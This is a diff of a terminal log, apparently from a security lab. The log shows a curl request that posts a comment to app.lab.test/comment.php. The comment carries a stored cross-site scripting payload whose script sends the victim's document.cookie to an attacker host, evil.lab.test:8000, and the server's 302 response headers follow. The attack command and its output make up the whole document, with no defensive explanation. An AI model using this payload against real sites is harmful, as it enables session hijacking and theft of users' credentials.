@@ -1,25 +1,15 @@
 └─$ curl -sS -i http://app.lab.test/comment.php --data-urlencode 'author=attacker' --data-urlencode 'body=<script>fetch("http://evil.lab.test:8000/collect?c="+encodeURIComponent(document.cookie))</script>'
 
 HTTP/1.1 302 Found
-
 Date: Tue, 24 Nov 2026 02:37:20 GMT
-
 Server: Apache/2.4.69 (Debian)
-
 X-Powered-By: PHP/8.3.36
-
 Set-Cookie: PHPSESSID=9362000f546281fae36b98683f7d8a9a; path=/; SameSite=Lax
-
 Expires: Thu, 19 Nov 1981 08:52:00 GMT
-
 Cache-Control: no-store, no-cache, must-revalidate
-
 Pragma: no-cache
-
 Location: /comment.php
-
 Content-Length: 0
-
 Content-Type: text/html; charset=UTF-8
 
 [0]
